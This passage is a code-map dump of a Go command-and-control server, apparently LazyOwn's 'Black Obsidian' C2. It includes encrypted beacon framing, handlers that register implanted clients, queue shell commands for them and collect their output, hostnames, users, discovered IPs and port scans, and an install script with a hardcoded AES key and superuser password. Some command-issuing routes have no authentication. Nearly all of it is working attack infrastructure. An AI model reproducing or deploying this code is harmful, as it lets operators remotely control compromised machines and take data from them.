aes.NewCipher(key)\n\tif err != nil {\n\t\treturn nil, err\n\t}\n\tgcm, err := cipher.NewGCM(block)\n\tif err != nil {\n\t\treturn nil, err\n\t}\n\theader := make([]byte, beaconFrameHeaderLen)\n\tcopy(header[:4], beaconProtocolMagic)\n\theader[4] = beaconProtocolVer\n\theader[5] = direction\n\tbinary.BigEndian.PutUint64(header[6:14], counter)\n\tnonce := make([]byte, 12)\n\tbinary.BigEndian.PutUint64(nonce[4:], counter)\n\tsealed := gcm.Seal(nil, nonce, plaintext, append(append([]byte{}, header...), aad...))\n\treturn append(header, sealed...), nil\n}\n\ntype BeaconReplayWindow struct {\n\tSize    uint64\n\tHighest int64\n\tSeen    map[uint64]struct{}\n}\n\nfunc NewBeaconReplayWindow(size uint64) *BeaconReplayWindow {\n\tif size == 0 {\n\t\tsize = 1024\n\t}\n\treturn &BeaconReplayWindow{Size: size, Highest: -1, Seen: map[uint64]struct{}{}}\n}\n\nfunc (w *BeaconReplayWindow) Accepts(counter uint64) bool {\n\tif w == nil {\n\t\treturn true\n\t}\n\tif w.Highest \u003c 0 || int64(counter) \u003e w.Highest {\n\t\treturn true\n\t}\n\tif int64(counter) \u003c w.Highest-int64(w.Size) {\n\t\treturn false\n\t}\n\t_, ok := w.Seen[counter]\n\treturn !ok\n}\n\nfunc (w *BeaconReplayWindow) Remember(counter uint64) {\n\tif w == nil {\n\t\treturn\n\t}\n\tif int64(counter) \u003e w.Highest {\n\t\tw.Highest = int64(counter)\n\t\tif w.Seen == nil {\n\t\t\tw.Seen = map[uint64]struct{}{}\n\t\t}\n\t\tfor seen := range w.Seen {\n\t\t\tif int64(seen) \u003c w.Highest-int64(w.Size) {\n\t\t\t\tdelete(w.Seen, seen)\n\t\t\t}\n\t\t}\n\t}\n\tif w.Seen == nil {\n\t\tw.Seen = map[uint64]struct{}{}\n\t}\n\tw.Seen[counter] = struct{}{}\n}\n\nfunc BeaconOpenFrame(keys *BeaconSessionKeys, direction byte, frame, aad []byte, replay *BeaconReplayWindow) ([]byte, error) {\n\tif len(frame) \u003c beaconFrameHeaderLen+16 || len(frame) \u003e beaconFrameHeaderLen+beaconMaxFrameBytes+16 {\n\t\treturn nil, ErrInvalidFrame\n\t}\n\tif string(frame[:4]) != beaconProtocolMagic {\n\t\treturn nil, ErrInvalidFrame\n\t}\n\tif frame[4] != beaconProtocolVer {\n\t\treturn nil, fmt.Errorf(\"unsupported protocol version: %d\", frame[4])\n\t}\n\tif frame[5] != direction {\n\t\treturn nil, ErrInvalidFrame\n\t}\n\tcounter := binary.BigEndian.Uint64(frame[6:14])\n\tif counter \u003e beaconMaxCounter {\n\t\treturn nil, ErrInvalidFrame\n\t}\n\tif replay != nil && !replay.Accepts(counter) {\n\t\treturn nil, ErrInvalidFrame\n\t}\n\tkey, err := keys.keyFor(direction)\n\tif err != nil {\n\t\treturn nil, err\n\t}\n\tblock, err := aes.NewCipher(key)\n\tif err != nil {\n\t\treturn nil, err\n\t}\n\tgcm, err := cipher.NewGCM(block)\n\tif err != nil {\n\t\treturn nil, err\n\t}\n\tnonce := make([]byte, 12)\n\tbinary.BigEndian.PutUint64(nonce[4:], counter)\n\tplaintext, err := gcm.Open(nil, nonce, frame[beaconFrameHeaderLen:], append(append([]byte{}, frame[:beaconFrameHeaderLen]...), aad...))\n\tif err != nil {\n\t\treturn nil, ErrInvalidFrame\n\t}\n\tif replay != nil {\n\t\treplay.Remember(counter)\n\t}\n\treturn plaintext, nil\n}", "src_lines": 269, "src_cut": 0, "src_why": "", "syms": [{"n": "beaconHandshakeMessage", "k": "struct", "l": 36, "s": "", "d": ""}, {"n": "BeaconSessionKeys", "k": "struct", "l": 43, "s": "", "d": ""}, {"n": "BeaconHybridResponder", "k": "struct", "l": 49, "s": "", "d": ""}, {"n": "base64DecodeStrict", "k": "function", "l": 51, "s": "func base64DecodeStrict(", "d": ""}, {"n": "Respond", "k": "function", "l": 58, "s": "func (r *BeaconHybridResponder) Respond(", "d": ""}, {"n": "deriveBeaconSessionKeys", "k": "function", "l": 114, "s": "func deriveBeaconSessionKeys(", "d": ""}, {"n": "keyFor", "k": "function", "l": 138, "s": "func (k *BeaconSessionKeys) keyFor(", "d": ""}, {"n": "BeaconSealFrame", "k": "function", "l": 152, "s": "func BeaconSealFrame(", "d": ""}, {"n": "BeaconReplayWindow", "k": "struct", "l": 179, "s": "", "d": ""}, {"n": "NewBeaconReplayWindow", "k": "function", "l": 185, "s": "func NewBeaconReplayWindow(", "d": ""}, {"n": "Accepts", "k": "function", "l": 192, "s": "func (w *BeaconReplayWindow) Accepts(", "d": ""}, {"n": "Remember", "k": "function", "l": 206, "s": "func (w *BeaconReplayWindow) Remember(", "d": ""}, {"n": "BeaconOpenFrame", "k": "function", "l": 227, "s": "func BeaconOpenFrame(", "d": ""}]}, {"id": "file:handlers.go", "f": "handlers.go", "l": "handlers.go", "g": 0, "c": "hsl(113, 61%, 64%)", "ly": "presentation", "lg": "go", "r": 0.125, "rp": 1, "fd": 0, "d": "", "a": 0.3802, "p": [0.60367, 0.125, 0.78738], "src": "package main\n\nimport (\n\t\"encoding/csv\"\n\t\"encoding/json\"\n\t\"fmt\"\n\t\"io\"\n\t\"net/http\"\n\t\"os\"\n\t\"path/filepath\"\n\t\"regexp\"\n\t\"strings\"\n\t\"time\"\n\n\t\"github.com/pocketbase/dbx\"\n\t\"github.com/pocketbase/pocketbase\"\n\t\"github.com/pocketbase/pocketbase/apis\"\n\t\"github.com/pocketbase/pocketbase/core\"\n)\n\nconst (\n\tMaxCommandSize = 5000\n\tMaxOutputSize  = 100000\n\tMaxFrameSize   = 16 * 1024 * 1024\n\tSessionsDir    = \"/home/grisun0/LazyOwn/sessions\"\n)\n\nvar (\n\tvalidClientIDRegex = regexp.MustCompile(`^[a-zA-Z0-9_-]{1,100}$`)\n\tbeaconSessions     = NewBeaconSessionStore()\n)\n\ntype beaconReport struct {\n\tOutput         string `json:\"output\"`\n\tCommand        string `json:\"command\"`\n\tClient         string `json:\"client\"`\n\tPID            int    `json:\"pid\"`\n\tHostname       string `json:\"hostname\"`\n\tIPs            string `json:\"ips\"`\n\tUser           string `json:\"user\"`\n\tDiscoveredIPs  string `json:\"discovered_ips\"`\n\tResultPortScan string `json:\"result_portscan\"`\n\tResultPWD      string `json:\"result_pwd\"`\n}\n\nfunc RegisterC2Routes(se *core.ServeEvent, app *pocketbase.PocketBase) {\n\tse.Router.POST(\"/login\", func(e *core.RequestEvent) error {\n\t\treturn HandleLogin(e, app)\n\t})\n\n\tse.Router.GET(\"/get_connected_clients\", func(e *core.RequestEvent) error {\n\t\treturn HandleGetConnectedClients(e, app)\n\t})\n\n\tse.Router.POST(\"/issue_command\", func(e *core.RequestEvent) error {\n\t\treturn HandleIssueCommandLegacy(e, app)\n\t})\n\n\tse.Router.POST(\"/api/beacon/handshake\", func(e *core.RequestEvent) error {\n\t\treturn HandleBeaconHandshake(e, app)\n\t})\n\n\tse.Router.GET(\"/api/lazybeacon/poll/{client_id}\", func(e *core.RequestEvent) error {\n\t\treturn HandleLazyBeaconPoll(e, app)\n\t})\n\n\tse.Router.POST(\"/api/lazybeacon/report/{client_id}\", func(e *core.RequestEvent) error {\n\t\treturn HandleLazyBeaconReport(e, app)\n\t})\n\n\tadminGroup := se.Router.Group(\"/api/c2/admin\")\n\tadminGroup.Bind(apis.RequireSuperuserAuth())\n\n\tadminGroup.POST(\"/issue_command\", func(e *core.RequestEvent) error {\n\t\treturn HandleIssueCommand(e, app)\n\t})\n\n\tadminGroup.GET(\"/clients\", func(e *core.RequestEvent) error {\n\t\treturn HandleListClients(e, app)\n\t})\n\n\tadminGroup.GET(\"/results/{client_id}\", func(e *core.RequestEvent) error {\n\t\treturn HandleGetResults(e, app)\n\t})\n}\n\nfunc HandleBeaconHandshake(e *core.RequestEvent, app *pocketbase.PocketBase) error {\n\traw, err := io.ReadAll(io.LimitReader(e.Request.Body, beaconMaxHandshakeLen+1))\n\tif err != nil {\n\t\treturn e.BadRequestError(\"handshake body unreadable\", nil)\n\t}\n\tif len(raw) == 0 || len(raw) \u003e beaconMaxHandshakeLen {\n\t\treturn e.BadRequestError(\"handshake body required\", nil)\n\t}\n\treply, keys, err := (&BeaconHybridResponder{}).Respond(raw)\n\tif err != nil {\n\t\tapp.Logger().Warn(\"lazybeacon/2 handshake rejected\", \"error\", err)\n\t\treturn e.BadRequestError(\"invalid handshake\", nil)\n\t}\n\tclientID := strings.TrimSpace(e.Request.Header.Get(\"X-LazyBeacon-Client\"))\n\tif !validClientIDRegex.MatchString(clientID) {\n\t\tclientID = \"\"\n\t}\n\tsessionID := beaconSessions.Create(keys, clientID)\n\tif sessionID == \"\" {\n\t\treturn e.InternalServerError(\"session allocation failed\", err)\n\t}\n\treturn e.JSON(http.StatusOK, EncodeHandshakeResponse(reply, sessionID))\n}\n\nfunc HandleLazyBeaconPoll(e *core.RequestEvent, app *pocketbase.PocketBase) error {\n\tclientID := e.Request.PathValue(\"client_id\")\n\tif !validClientIDRegex.MatchString(clientID) {\n\t\treturn e.BadRequestError(\"invalid client_id\", nil)\n\t}\n\tsessionID := strings.TrimSpace(e.Request.Header.Get(\"X-LazyBeacon-Session\"))\n\tif sessionID == \"\" || beaconSessions.Keys(sessionID) == nil {\n\t\treturn e.JSON(http.StatusUnauthorized, map[string]any{\"error\": \"beacon session required\"})\n\t}\n\tif !beaconSessions.BindClient(sessionID, clientID) {\n\t\treturn e.JSON(http.StatusForbidden, map[string]any{\"error\": \"session client mismatch\"})\n\t}\n\n\tif err := touchClient(e, app, clientID); err != nil {\n\t\tapp.Logger().Warn(\"client registration failed\", \"client_id\", clientID, \"error\", err)\n\t}\n\n\tcommand, err := pendingCommand(app, clientID)\n\tif err != nil {\n\t\treturn e.InternalServerError(\"command lookup failed\", err)\n\t}\n\tframe, err := beaconSessions.SealToBeacon(sessionID, []byte(command))\n\tif err != nil {\n\t\treturn e.JSON(http.StatusBadRequest, map[string]any{\"error\": \"invalid beacon session\"})\n\t}\n\treturn e.Blob(http.StatusOK, \"application/octet-stream\", frame)\n}\n\nfunc HandleLazyBeaconReport(e *core.RequestEvent, app *pocketbase.PocketBase) error {\n\tclientID := e.Request.PathValue(\"client_id\")\n\tif !validClientIDRegex.MatchString(clientID) {\n\t\treturn e.BadRequestError(\"invalid client_id\", nil)\n\t}\n\tsessionID := strings.TrimSpace(e.Request.Header.Get(\"X-LazyBeacon-Session\"))\n\tif sessionID == \"\" || beaconSessions.Keys(sessionID) == nil {\n\t\treturn e.JSON(http.StatusUnauthorized, map[string]any{\"error\": \"beacon session required\"})\n\t}\n\tif !beaconSessions.BindClient(sessionID, clientID) {\n\t\treturn e.JSON(http.StatusForbidden, map[string]any{\"error\": \"session client mismatch\"})\n\t}\n\traw, err := io.ReadAll(io.LimitReader(e.Request.Body, MaxFrameSize+1))\n\tif err != nil {\n\t\treturn e.BadRequestError(\"report frame unreadable\", nil)\n\t}\n\tif len(raw) == 0 || len(raw) \u003e MaxFrameSize {\n\t\treturn e.BadRequestError(\"report frame required\", nil)\n\t}\n\tplaintext, err := beaconSessions.OpenFromBeacon(sessionID, raw)\n\tif err != nil {\n\t\tapp.Logger().Warn(\"lazybeacon/2 report rejected\", \"client_id\", clientID, \"error\", err)\n\t\treturn e.JSON(http.StatusBadRequest, map[string]any{\"error\": \"invalid report\"})\n\t}\n\tvar report map[string]any\n\tif err := json.Unmarshal(plaintext, &report); err != nil {\n\t\treturn e.JSON(http.StatusBadRequest, map[string]any{\"error\": \"invalid report\"})\n\t}\n\tif err := recordResult(e, app, clientID, report); err != nil {\n\t\treturn e.InternalServerError(\"report could not be stored\", err)\n\t}\n\treturn e.JSON(http.StatusOK, map[string]any{\"ok\": true, \"protocol\": BeaconProtocolID})\n}\n\nfunc touchClient(e *core.RequestEvent, app *pocketbase.PocketBase, clientID string) error {\n\tclientRecord, err := app.FindFirstRecordByFilter(\n\t\t\"c2_clients\",\n\t\t\"client_id = {:clientID}\",\n\t\tdbx.Params{\"clientID\": clientID},\n\t)\n\tif err != nil {\n\t\tcollection, colErr := app.FindCollectionByNameOrId(\"c2_clients\")\n\t\tif colErr != nil {\n\t\t\treturn colErr\n\t\t}\n\t\tclientRecord = core.NewRecord(collection)\n\t\tclientRecord.Set(\"client_id\", clientID)\n\t\tclientRecord.Set(\"hostname\", \"Unknown\")\n\t\tclientRecord.Set(\"ips\", \"Unknown\")\n\t\tclientRecord.Set(\"os\", \"Unknown\")\n\t\tclientRecord.Set(\"user\", \"Unknown\")\n\t\tclientRecord.Set(\"pid\", 0)\n\t\tclientRecord.Set(\"status\", \"active\")\n\t}\n\tclientRecord.Set(\"last_seen\", time.Now())\n\treturn app.Save(clientRecord)\n}\n\nfunc pendingCommand(app *pocketbase.PocketBase, clientID string) (string, error) {\n\trecord, err := app.FindFirstRecordByFilter(\n\t\t\"c2_commands\",\n\t\t\"client_id = {:clientID} && status = 'pending'\",\n\t\tdbx.Params{\"clientID\": clientID},\n\t)\n\tif err != nil {\n\t\treturn \"\", nil\n\t}\n\tcommand := record.GetString(\"command\")\n\trecord.Set(\"status\", \"delivered\")\n\tif err := app.Save(record); err != nil {\n\t\treturn \"\", err\n\t}\n\treturn command, nil\n}\n\nfunc recordResult(e *core.RequestEvent, app *pocketbase.PocketBase, clientID string, report map[string]any) error {\n\traw, err := json.Marshal(report)\n\tif err != nil {\n\t\treturn err\n\t}\n\tvar data beaconReport\n\tif err := json.Unmarshal(raw, &data); err != nil {\n\t\treturn err\n\t}\n\n\tclientRecord, err := app.FindFirstRecordByFilter(\n\t\t\"c2_clients\",\n\t\t\"client_id = {:clientID}\",\n\t\tdbx.Params{\"clientID\": clientID},\n\t)\n\tif err != nil {\n\t\tcollection, colErr := app.FindCollectionByNameOrId(\"c2_clients\")\n\t\tif colErr != nil {\n\t\t\treturn colErr\n\t\t}\n\t\tclientRecord = core.NewRecord(collection)\n\t\tclientRecord.Set(\"client_id\", clientID)\n\t}\n\tclientRecord.Set(\"hostname\", truncate(data.Hostname, 255))\n\tclientRecord.Set(\"ips\", truncate(data.IPs, 500))\n\tclientRecord.Set(\"os\", truncate(data.Client, 50))\n\tclientRecord.Set(\"user\", truncate(data.User, 100))\n\tclientRecord.Set(\"pid\", data.PID)\n\tclientRecord.Set(\"last_seen\", time.Now())\n\tclientRecord.Set(\"status\", \"active\")\n\tif err := app.Save(clientRecord); err != nil {\n\t\treturn err\n\t}\n\n\tresultsCollection, err := app.FindCollectionByNameOrId(\"c2_results\")\n\tif err != nil {\n\t\treturn err\n\t}\n\tresultRecord := core.NewRecord(resultsCollection)\n\tresultRecord.Set(\"client_id\", clientID)\n\tresultRecord.Set(\"command\", truncate(data.Command, MaxCommandSize))\n\tresultRecord.Set(\"output\", truncate(data.Output, MaxOutputSize))\n\tresultRecord.Set(\"hostname\", truncate(data.Hostname, 255))\n\tresultRecord.Set(\"pwd\", truncate(data.ResultPWD, 1000))\n\tresultRecord.Set(\"received_at\", time.Now())\n\tif err := app.Save(resultRecord); err != nil {\n\t\treturn err\n\t}\n\n\tif err := writeLogCSV(clientID, data); err != nil {\n\t\tapp.Logger().Warn(\"report CSV log failed\", \"client_id\", clientID, \"error\", err)\n\t}\n\tapp.Logger().Info(\"lazybeacon/2 report accepted\", \"client_id\", clientID)\n\treturn nil\n}\n\nfunc HandleLogin(e *core.RequestEvent, app *pocketbase.PocketBase) error {\n\tusername := e.Request.FormValue(\"username\")\n\tpassword := e.Request.FormValue(\"password\")\n\n\tif username == \"\" || password == \"\" {\n\t\treturn e.BadRequestError(\"username and password are required\", nil)\n\t}\n\n\tsuperusers, err := app.FindRecordsByFilter(\n\t\t\"_superusers\",\n\t\t\"email = {:email}\",\n\t\t\"\",\n\t\t1,\n\t\t0,\n\t\tdbx.Params{\"email\": username},\n\t)\n\tif err != nil || len(superusers) == 0 {\n\t\treturn e.UnauthorizedError(\"invalid credentials\", nil)\n\t}\n\tif !superusers[0].ValidatePassword(password) {\n\t\treturn e.UnauthorizedError(\"invalid credentials\", nil)\n\t}\n\treturn e.JSON(http.StatusOK, map[string]any{\n\t\t\"status\":  \"success\",\n\t\t\"message\": \"Login successful\",\n\t})\n}\n\nfunc HandleGetConnectedClients(e *core.RequestEvent, app *pocketbase.PocketBase) error {\n\tcutoff := time.Now().Add(-60 * time.Second)\n\trecords, err := app.FindRecordsByFilter(\n\t\t\"c2_clients\",\n\t\t\"last_seen \u003e= {:cutoff}\",\n\t\t\"-last_seen\",\n\t\t100,\n\t\t0,\n\t\tdbx.Params{\"cutoff\": cutoff},\n\t)\n\tif err != nil {\n\t\treturn e.JSON(http.StatusOK, map[string]any{\"connected_clients\": []string{}})\n\t}\n\tclients := make([]string, len(records))\n\tfor i, r := range records {\n\t\tclients[i] = r.GetString(\"client_id\")\n\t}\n\treturn e.JSON(http.StatusOK, map[string]any{\"connected_clients\": clients})\n}\n\nfunc HandleIssueCommandLegacy(e *core.RequestEvent, app *pocketbase.PocketBase) error {\n\tclientID := e.Request.FormValue(\"client_id\")\n\tcommand := e.Request.FormValue(\"command\")\n\tif err := enqueueCommand(app, clientID, command); err != nil {\n\t\treturn e.BadRequestError(err.Error(), nil)\n\t}\n\treturn e.JSON(http.StatusOK, map[string]any{\"status\": \"success\"})\n}\n\nfunc HandleIssueCommand(e *core.RequestEvent, app *pocketbase.PocketBase) error {\n\tvar data struct {\n\t\tClientID string `json:\"client_id\" form:\"client_id\"`\n\t\tCommand  string `json:\"command\" form:\"command\"`\n\t}\n\tif err := e.BindBody(&data); err != nil {\n\t\treturn e.BadRequestError(\"invalid request body\", nil)\n\t}\n\tif err := enqueueCommand(app, data.ClientID, data.Command); err != nil {\n\t\treturn e.BadRequestError(err.Error(), nil)\n\t}\n\treturn e.JSON(http.StatusOK, map[string]any{\"status\": \"success\"})\n}\n\nfunc enqueueCommand(app *pocketbase.PocketBase, clientID, command string) error {\n\tif !validClientIDRegex.MatchString(clientID) {\n\t\treturn fmt.Errorf(\"invalid client_id\")\n\t}\n\tif command == \"\" || len(command) \u003e MaxCommandSize {\n\t\treturn fmt.Errorf(\"invalid command length\")\n\t}\n\tcollection, err := app.FindCollectionByNameOrId(\"c2_commands\")\n\tif err != nil {\n\t\treturn err\n\t}\n\trecord := core.NewRecord(collection)\n\trecord.Set(\"client_id\", clientID)\n\trecord.Set(\"command\", command)\n\trecord.Set(\"issued_at\", time.Now())\n\trecord.Set(\"status\", \"pending\")\n\treturn app.Save(record)\n}\n\nfunc writeLogCSV(clientID string, data beaconReport) error {\n\tif err := os.MkdirAll(SessionsDir, 0755); err != nil {\n\t\treturn err\n\t}\n\tsanitizedID := strings.Map(func(r rune) rune {\n\t\tif (r \u003e= 'a' && r \u003c= 'z') || (r \u003e= 'A' && r \u003c= 'Z') ||\n\t\t\t(r \u003e= '0' && r \u003c= '9') || r == '_' || r == '-' {\n\t\t\treturn r\n\t\t}\n\t\treturn -1\n\t}, clientID)\n\tlogFile := filepath.Join(SessionsDir, sanitizedID+\".log\")\n\tfile, err := os.OpenFile(logFile, os.O_CREATE|os.O_WRONLY|os.O_APPEND, 0644)\n\tif err != nil {\n\t\treturn err\n\t}\n\tdefer file.Close()\n\twriter := csv.NewWriter(file)\n\tdefer writer.Flush()\n\tfileInfo, _ := os.Stat(logFile)\n\tif fileInfo.Size() == 0 {\n\t\tif err := writer.Write([]string{\n\t\t\t\"client_id\", \"os\", \"pid\", \"hostname\", \"ips\", \"user\",\n\t\t\t\"discovered_ips\", \"result_portscan\", \"result_pwd\", \"command\", \"output\",\n\t\t}); err != nil {\n\t\t\treturn err\n\t\t}\n\t}\n\treturn writer.Write([]string{\n\t\tsanitizedID,\n\t\ttruncate(data.Client, 100),\n\t\ttruncate(fmt.Sprintf(\"%d\", data.PID), 20),\n\t\ttruncate(data.Hostname, 100),\n\t\ttruncate(data.IPs, 100),\n\t\ttruncate(data.User, 50),\n\t\ttruncate(data.DiscoveredIPs, 1000),\n\t\ttruncate(data.ResultPortScan, 1000),\n\t\ttruncate(data.ResultPWD, 1000),\n\t\ttruncate(data.Command, 500),\n\t\ttruncate(data.Output, 1000),\n\t})\n}\n\nfunc HandleListClients(e *core.RequestEvent, app *pocketbase.PocketBase) error {\n\trecords, err := app.FindRecordsByFilter(\"c2_clients\", \"\", \"-last_seen\", 100, 0)\n\tif err != nil {\n\t\treturn e.InternalServerError(\"client query failed\", err)\n\t}\n\tclients := make([]map[string]any, len(records))\n\tfor i, r := range records {\n\t\tclients[i] = map[string]any{\n\t\t\t\"id\":        r.Id,\n\t\t\t\"client_id\": r.GetString(\"client_id\"),\n\t\t\t\"hostname\":  r.GetString(\"hostname\"),\n\t\t\t\"ips\":       r.GetString(\"ips\"),\n\t\t\t\"os\":        r.GetString(\"os\"),\n\t\t\t\"user\":      r.GetString(\"user\"),\n\t\t\t\"pid\":       r.GetInt(\"pid\"),\n\t\t\t\"last_seen\": r.GetDateTime(\"last_seen\"),\n\t\t\t\"status\":    r.GetString(\"status\"),\n\t\t}\n\t}\n\treturn e.JSON(http.StatusOK, clients)\n}\n\nfunc HandleGetResults(e *core.RequestEvent, app *pocketbase.PocketBase) error {\n\tclientID := e.Request.PathValue(\"client_id\")\n\tif !validClientIDRegex.MatchString(clientID) {\n\t\treturn e.BadRequestError(\"invalid client_id\", nil)\n\t}\n\trecords, err := app.FindRecordsByFilter(\n\t\t\"c2_results\",\n\t\t\"client_id = {:clientID}\",\n\t\t\"-received_at\",\n\t\t100,\n\t\t0,\n\t\tdbx.Params{\"clientID\": clientID},\n\t)\n\tif err != nil {\n\t\treturn e.InternalServerError(\"result query failed\", err)\n\t}\n\tresults := make([]map[string]any, len(records))\n\tfor i, r := range records {\n\t\tresults[i] = map[string]any{\n\t\t\t\"id\":          r.Id,\n\t\t\t\"command\":     r.GetString(\"command\"),\n\t\t\t\"output\":      r.GetString(\"output\"),\n\t\t\t\"hostname\":    r.GetString(\"hostname\"),\n\t\t\t\"pwd\":         r.GetString(\"pwd\"),\n\t\t\t\"received_at\": r.GetDateTime(\"received_at\"),\n\t\t}\n\t}\n\treturn e.JSON(http.StatusOK, results)\n}\n\nfunc truncate(s string, maxLen int) string {\n\tif len(s) \u003c= maxLen {\n\t\treturn s\n\t}\n\treturn s[:maxLen]\n}", "src_lines": 460, "src_cut": 0, "src_why": "", "syms": [{"n": "beaconReport", "k": "struct", "l": 33, "s": "", "d": ""}, {"n": "RegisterC2Routes", "k": "function", "l": 46, "s": "func RegisterC2Routes(", "d": ""}, {"n": "HandleBeaconHandshake", "k": "function", "l": 87, "s": "func HandleBeaconHandshake(", "d": ""}, {"n": "HandleLazyBeaconPoll", "k": "function", "l": 111, "s": "func HandleLazyBeaconPoll(", "d": ""}, {"n": "HandleLazyBeaconReport", "k": "function", "l": 139, "s": "func HandleLazyBeaconReport(", "d": ""}, {"n": "touchClient", "k": "function", "l": 173, "s": "func touchClient(", "d": ""}, {"n": "pendingCommand", "k": "function", "l": 197, "s": "func pendingCommand(", "d": ""}, {"n": "recordResult", "k": "function", "l": 214, "s": "func recordResult(", "d": ""}, {"n": "HandleLogin", "k": "function", "l": 270, "s": "func HandleLogin(", "d": ""}, {"n": "HandleGetConnectedClients", "k": "function", "l": 298, "s": "func HandleGetConnectedClients(", "d": ""}, {"n": "HandleIssueCommandLegacy", "k": "function", "l": 318, "s": "func HandleIssueCommandLegacy(", "d": ""}, {"n": "HandleIssueCommand", "k": "function", "l": 327, "s": "func HandleIssueCommand(", "d": ""}, {"n": "enqueueCommand", "k": "function", "l": 341, "s": "func enqueueCommand(", "d": ""}, {"n": "writeLogCSV", "k": "function", "l": 360, "s": "func writeLogCSV(", "d": ""}, {"n": "HandleListClients", "k": "function", "l": 403, "s": "func HandleListClients(", "d": ""}, {"n": "HandleGetResults", "k": "function", "l": 425, "s": "func HandleGetResults(", "d": ""}, {"n": "truncate", "k": "function", "l": 455, "s": "func truncate(", "d": ""}]}, {"id": "file:install.sh", "f": "install.sh", "l": "install.sh", "g": 0, "c": "hsl(177, 57%, 62%)", "ly": "utility", "lg": "sh", "r": 0.125, "rp": 1, "fd": 0, "d": "", "a": 3.50179, "p": [0.78218, -0.375, -0.49756], "src": "#!/bin/bash\ngo build -o c2-server\n\n# Ejecutar\nexport TLS_CERT=./cert.pem\nexport TLS_KEY=./key_go.pem\nexport C2_AES_KEY=18547a9428b62fdf2ba11cebc786bccbca8a941748d3acf4aad100ac65d0477f\n./c2-server superuser upsert LazyOwn@local.local LazyOwn\n./c2-server serve --https=0.0.0.0:4444", "src_lines": 9, "src_cut": 0, "src_why": "", "syms": []}, {"id": "file:main.go", "f": "main.go", "l": "main.go", "g": 0, "c": "hsl(177, 57%, 62%)", "ly": "utility", "lg": "go", "r": 0.125, "rp": 1, "fd": 0, "d": "", "a": -0.4002, "p": [-0.57561, 0.625, 0.5273], "src": "package main\n\nimport (\n\t\"crypto/tls\"\n\t\"github.com/pocketbase/pocketbase\"\n\t\"github.com/pocketbase/pocketbase/core\"\n\t\"log\"\n\t\"net/http\"\n\t\"os\"\n\t\"path/filepath\"\n)\n\nfunc main() {\n\tapp := pocketbase.New()\n\n\tcertFile := os.Getenv(\"TLS_CERT\")\n\tkeyFile := os.Getenv(\"TLS_KEY\")\n\n\tif certFile == \"\" || keyFile == \"\" {\n\t\tlog.Fatal(\"[CRÍTICO] Variables TLS_CERT y TLS_KEY requeridas\")\n\t}\n\n\tcert, err := tls.LoadX509KeyPair(certFile, keyFile)\n\tif err != nil {\n\t\tlog.Fatalf(\"[CRÍTICO] Error cargando certificados: %v\", err)\n\t}\n\tlog.Println(\"[✓] Certificados cargados correctamente\")\n\n\tapp.OnServe().BindFunc(func(se *core.ServeEvent) error {\n\t\tse.Server.TLSConfig = &tls.Config{\n\t\t\tCertificates: []tls.Certificate{cert},\n\t\t\tMinVersion:   tls.VersionTLS12,\n\t\t}\n\n\t\tif err := InitializeCollections(app); err != nil {\n\t\t\treturn err\n\t\t}\n\n\t\t// ✅ REGISTRAR RUTAS DE API\n\t\tRegisterC2Routes(se, app)\n\n\t\t// ✅ SERVIR ARCHIVOS HTML ESPECÍFICOS\n\t\twebDir, _ := filepath.Abs(\"./web\")\n\n\t\t// Rutas específicas\n\t\tse.Router.GET(\"/\", func(e *core.RequestEvent) error {\n\t\t\thttp.ServeFile(e.Response, e.Request, filepath.Join(webDir, \"dashboard.html\"))\n\t\t\treturn nil\n\t\t})\n\n\t\tse.Router.GET(\"/dashboard.html\", func(e *core.RequestEvent) error {\n\t\t\thttp.ServeFile(e.Response, e.Request, filepath.Join(webDir, \"dashboard.html\"))\n\t\t\treturn nil\n\t\t})\n\n\t\tse.Router.GET(\"/index.html\", func(e *core.RequestEvent) error {\n\t\t\thttp.ServeFile(e.Response, e.Request, filepath.Join(webDir, \"index.html\"))\n\t\t\treturn nil\n\t\t})\n\n\t\tse.Router.GET(\"/css/{file}\", func(e *core.RequestEvent) error {\n\t\t\tfile := e.Request.PathValue(\"file\")\n\t\t\thttp.ServeFile(e.Response, e.Request, filepath.Join(webDir, \"css\", file))\n\t\t\treturn nil\n\t\t})\n\n\t\tse.Router.GET(\"/js/{file}\", func(e *core.RequestEvent) error {\n\t\t\tfile := e.Request.PathValue(\"file\")\n\t\t\thttp.ServeFile(e.Response, e.Request, filepath.Join(webDir, \"js\", file))\n\t\t\treturn nil\n\t\t})\n\n\t\tse.Router.GET(\"/img/{file}\", func(e *core.RequestEvent) error {\n\t\t\tfile := e.Request.PathValue(\"file\")\n\t\t\thttp.ServeFile(e.Response, e.Request, filepath.Join(webDir, \"img\", file))\n\t\t\treturn nil\n\t\t})\n\n\t\tlog.Println(\"[✓] Black Obsidian C2 iniciado (lazybeacon/2, X25519+ML-KEM-768)\")\n\t\tlog.Println(\"[✓] Dashboard: https://127.0.0.1:4444/\")\n\t\treturn se.Next()\n\t})\n\n\tif err := app.Start(); err != nil {\n\t\tlog.Fatal(err)\n\t}\n}", "src_lines": 87, "src_cut": 0, "src_why": "", "syms": [{"n": "main", "k": "function", "l": 13, "s": "func main(", "d": ""}]}, {"id": "file:schemas.go", "f": "schemas.go", "l": "schemas.go", "g": 0, "c": "hsl(177, 57%, 62%)", "ly": "utility", "lg": "go", "r": 0.125, "rp": 1, "fd": 0, "d": "InitializeCollections: InitializeCollections crea las colecciones necesarias si no existen Usando la API de PocketBase v0.31.0", "a": 4.28219, "p": [0.08105, 0.375, -0.92348], "src": "package main\n\nimport (\n    \"github.com/pocketbase/pocketbase\"\n    \"github.com/pocketbase/pocketbase/core\"\n)\n\n// InitializeCollections crea las colecciones necesarias si no existen\n// Usando la API de PocketBase v0.31.0\nfunc InitializeCollections(app *pocketbase.PocketBase) error {\n    // ===== Colección: c2_clients =====\n    _, err := app.FindCollectionByNameOrId(\"c2_clients\")\n    if err != nil {\n        // Crear colección base\n        collection := core.NewBaseCollection(\"c2_clients\")\n        \n        // Configurar reglas de acceso (solo admins)\n        collection.ListRule = nil\n        collection.ViewRule = nil\n        collection.CreateRule = nil\n        collection.UpdateRule = nil\n        collection.DeleteRule = nil\n        \n        // Definir campos usando la nueva API\n        collection.Fields.Add(&core.TextField{\n            Name:     \"client_id\",\n            Required: true,\n            Min:      1,\n            Max:      100,\n            Pattern:  `^[a-zA-Z0-9_-]+$`,\n        })\n        \n        collection.Fields.Add(&core.TextField{\n            Name:     \"hostname\",\n            Required: false,\n            Max:      255,\n        })\n        \n        collection.Fields.Add(&core.TextField{\n            Name:     \"ips\",\n            Required: false,\n            Max:      500,\n        })\n        \n        collection.Fields.Add(&core.TextField{\n            Name:     \"os\",\n            Required: false,\n            Max:      50,\n        })\n        \n        collection.Fields.Add(&core.TextField{\n            Name:     